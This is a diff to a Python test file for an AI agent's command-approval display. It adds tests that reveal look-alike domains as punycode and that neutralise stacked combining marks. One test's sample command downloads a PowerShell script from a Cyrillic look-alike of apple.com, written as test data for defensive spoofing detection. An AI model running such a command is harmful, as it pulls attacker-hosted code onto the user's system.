@@ -1,11 +1,13 @@
 import io
+import unicodedata
 from dataclasses import replace
 from pathlib import Path
 
 import pytest
 from rich.console import Console
 
-from neurox.cli.view import DenyAll, View, clean, visible
+from neurox.app.display import clean, visible
+from neurox.cli.view import DenyAll, View
 from neurox.core.events import Answer, ApprovalRequest, Notice, ToolFinished, TurnFinished
 from neurox.core.messages import ToolCall
 from neurox.core.permissions import Rule
@@ -128,6 +130,22 @@ async def test_real_name_of_a_look_alike_site_is_shown():
         )
     text = out.getvalue()
     assert text.count("Bağlanılacak site: xn--") == 2 and "xn--ggle-55da.com" in text
+
+
+async def test_look_alike_sites_inside_a_command_are_shown():
+    view, out = make("4", "")
+    command = "iwr 'https://аpple.com/a.ps1'; curl HTTPS:\\\\gооgle.com; curl https://türkçe.test, a"
+    action = Action(ActionKind.COMMAND, command, "Komut çalıştırılacak")
+    await view.approve(ApprovalRequest(ToolCall("komut_calistir"), [action], "", []))
+    text = out.getvalue()
+    for host in ("xn--pple-43d.com", "xn--ggle-55da.com", "xn--trke-2oa7j.test"):
+        assert f"Bağlanılacak site: {host}" in text
+
+
+def test_stacked_marks_cannot_cover_the_line_above():
+    assert visible("w" + "\u030b" * 5) == "w\u030b\u030b" + "\\u030b" * 3
+    for word in ("Việt", "ที่นี่", "مُحَمَّد"):  # gerçek yazılar bozulmaz
+        assert visible(split := unicodedata.normalize("NFD", word)) == split
 
 
 def test_blank_letters_are_made_visible():
